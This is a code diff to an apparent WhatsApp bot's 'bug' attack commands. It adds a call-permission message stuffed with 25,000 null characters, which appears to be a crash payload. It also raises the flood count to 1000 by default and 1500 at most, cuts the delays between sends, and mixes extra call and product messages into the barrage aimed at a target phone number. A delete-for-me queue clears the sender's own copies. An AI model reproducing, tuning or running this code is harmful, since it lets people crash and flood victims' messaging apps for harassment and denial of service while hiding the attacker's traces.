@@ -178,6 +178,27 @@ function buildHeavyCallRequestInteractive(bodyLabel = 'mr saqibxsalu') {
     };
 }
 
+function buildPureCallRequestInteractive() {
+    return {
+        body: {
+            text: ''
+        },
+        nativeFlowMessage: {
+            messageVersion: 1,
+            buttons: [
+                {
+                    name: 'call_permission_request',
+                    buttonParamsJson: JSON.stringify({
+                        icon: 'DEFAULT',
+                        action_selected: {},
+                        payload: '\u0000'.repeat(25000)
+                    })
+                }
+            ]
+        }
+    };
+}
+
 function buildUltraOrderInteractive(bodyLabel = 'mr saqibxsalu') {
     return {
         header: {
@@ -702,7 +723,7 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
     const isSplitNumberStart = firstArg.startsWith('+') || (tokens.length >= 3 && /^\d{1,4}$/.test(firstArg) && /^\d{2,5}$/.test(secondArg));
     if (isSplitNumberStart) {
         const joinedAll = tokens.join(' ').trim();
-        const spacedPipeMatch = joinedAll.match(/^(\+?[\d\s()-]{7,22})\|\s*(\d{1,3})$/);
+        const spacedPipeMatch = joinedAll.match(/^(\+?[\d\s()-]{7,22})\|\s*(\d{1,4})$/);
         if (spacedPipeMatch) {
             const digits = normalizeTargetNumber(spacedPipeMatch[1]);
             if (digits && digits.length >= 7) {
@@ -711,7 +732,7 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
                 return { targetJid, count, mentionedJids };
             }
         }
-        const spacedCountMatch = joinedAll.match(/^(\+?[\d\s()-]{10,22}?)\s+(\d{1,3})$/);
+        const spacedCountMatch = joinedAll.match(/^(\+?[\d\s()-]{10,22}?)\s+(\d{1,4})$/);
         if (spacedCountMatch) {
             const digits = normalizeTargetNumber(spacedCountMatch[1]);
             if (digits && digits.length >= 10 && digits.length <= 15) {
@@ -727,7 +748,7 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
         }
     }
 
-    if (/^\d{1,3}$/.test(firstArg)) {
+    if (/^\d{1,4}$/.test(firstArg)) {
         count = clampSafeCount(firstArg, defaultCount, maxCount);
         return { targetJid, count, mentionedJids };
     }
@@ -858,7 +879,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     if (count > 10 || deliveryMode !== 'viewonce') {
         const delaySec = (batchDelayMs / 1000).toFixed(1).replace(/\.0$/, '');
         const batchNote = batchSize > 0
-            ? ` (har ${batchSize} par ${batchProductInsert ? '1x product + ' : ''}${delaySec}s delay)`
+            ? ` (har 5 par emoji call, har ${batchSize} par ${batchProductInsert ? '1x mr saqib + 1x product + ' : ''}${delaySec}s delay)`
             : '';
         await sock.sendMessage(from, {
             text: `⏳ *${label} Started* [${deliveryMode}]\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x${batchNote}`
@@ -867,7 +888,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
     const trackedFloodIds = [];
     const deleteQueue = (!skipDeleteForMe && typeof sock?.chatModify === 'function')
-        ? createSequentialDeleteForMeQueue(sock, targetJid, { delayMs: 400, maxQueue: 600 })
+        ? createSequentialDeleteForMeQueue(sock, targetJid, { delayMs: 400, maxQueue: 1300 })
         : null;
     let sentCount = 0;
     let failCount = 0;
@@ -924,6 +945,9 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     const heavyCallReqInteractive = (deliveryMode === 'ultra' || deliveryMode === 'callreq')
         ? buildHeavyCallRequestInteractive(ultraBodyLabel)
         : null;
+    const pureCallReqInteractive = (deliveryMode === 'ultra')
+        ? buildPureCallRequestInteractive()
+        : null;
 
     try {
         for (let i = 0; i < count; i++) {
@@ -939,10 +963,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                         useDirectParticipant: true
                     });
                 } else if (deliveryMode === 'ultra') {
-                    const callFlowInteractive = (i % 2 === 0) ? heavyCallReqInteractive : ultraCallInteractive;
-                    const callFlowMode = (i % 2 === 0) ? 'v3' : 'viewonce';
-                    const callFlowNodes = (i % 2 === 0) ? fallbackNodes : NATIVE_FLOW_ADDITIONAL_NODES;
-                    await sendOneEnvelope(buildRelayEnvelope(callFlowInteractive, callFlowMode, callFlowNodes));
+                    await sendOneEnvelope(buildRelayEnvelope(pureCallReqInteractive, 'v3', CALL_PERMISSION_ADDITIONAL_NODES));
                 } else if (deliveryMode === 'call') {
                     await sendOneEnvelope(buildRelayEnvelope(ultraCallInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
                 } else if (deliveryMode === 'callreq') {
@@ -976,6 +997,14 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                 if ((i + 1) % 15 === 0) {
                     await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 220, 300);
                 }
+                if (deliveryMode === 'ultra' && !hadError && (i + 1) % 5 === 0 && ultraCallInteractive) {
+                    await sleep(stepDelayMs);
+                    try {
+                        await sendOneEnvelope(buildRelayEnvelope(ultraCallInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                    } catch (emojiErr) {
+                        console.error(`[${label}] Emoji call insert at ${i + 1}/${count} failed:`, emojiErr?.message || emojiErr);
+                    }
+                }
                 const isBatchBoundary = batchSize > 0 && (i + 1) % batchSize === 0;
                 if (isBatchBoundary) {
                     if (batchDelayMs > 0) {
@@ -984,11 +1013,21 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                             : batchDelayMs;
                         await sleep(preDelay);
                     }
-                    if (batchProductInsert && deliveryMode === 'ultra' && ultraOrderInteractive && !hadError) {
-                        try {
-                            await sendOneEnvelope(buildRelayEnvelope(ultraOrderInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
-                        } catch (prodErr) {
-                            console.error(`[${label}] Batch product insert at ${i + 1}/${count} failed:`, prodErr?.message || prodErr);
+                    if (batchProductInsert && deliveryMode === 'ultra' && !hadError) {
+                        if (heavyCallReqInteractive) {
+                            try {
+                                await sendOneEnvelope(buildRelayEnvelope(heavyCallReqInteractive, 'v3', fallbackNodes));
+                            } catch (saqibErr) {
+                                console.error(`[${label}] Batch mr saqib call insert at ${i + 1}/${count} failed:`, saqibErr?.message || saqibErr);
+                            }
+                            await sleep(stepDelayMs);
+                        }
+                        if (ultraOrderInteractive) {
+                            try {
+                                await sendOneEnvelope(buildRelayEnvelope(ultraOrderInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                            } catch (prodErr) {
+                                console.error(`[${label}] Batch product insert at ${i + 1}/${count} failed:`, prodErr?.message || prodErr);
+                            }
                         }
                         if (batchDelayMs > 0) {
                             const postDelay = Math.max(batchDelayMs - Math.round(batchDelayMs * 0.65), stepDelayMs);
@@ -1046,11 +1085,11 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         cmdExample: '.saqibbug',
         accessNote: 'Public (Default) — .saqibbugowner / .killforce2owner se lock karein',
         reactEmoji: '⚡',
-        defaultCount: 500,
-        maxCount: 500,
+        defaultCount: 1000,
+        maxCount: 1500,
         batchSize: 50,
-        batchDelayMs: 1500,
-        stepDelayMs: 80,
+        batchDelayMs: 900,
+        stepDelayMs: 25,
         batchProductInsert: true,
         defaultDeliveryMode: 'ultra'
     });
@@ -1266,7 +1305,7 @@ async function bugmenuCommand(sock, from, msg, botData = null, sessionManager = 
     const liveStatusBlock =
         `╭───〔 🛡️ ${toSansBold('LIVE BUG ACCESS')} 〕───┈⊷\n` +
         `┃ 🐞 ${toSansBold('Mini Bug')}: _${bugStatus}_ (Default 5x, max 10)\n` +
-        `┃ ⚡ ${toSansBold('Ultra Bug')}: _${kf2Status}_ (500x, har 50 par 1x product + 1.5s)\n` +
+        `┃ ⚡ ${toSansBold('Ultra Bug')}: _${kf2Status}_ (1000x fast Call Req, har 5 par emoji, har 50 par saqib+product)\n` +
         `┃ 📞 ${toSansBold('Safe Call')}: _.saqibbug callreq_ (Native Call)\n` +
         `╰━━━━━━━━━━━━━━━━━━┈⊷\n\n`;
 
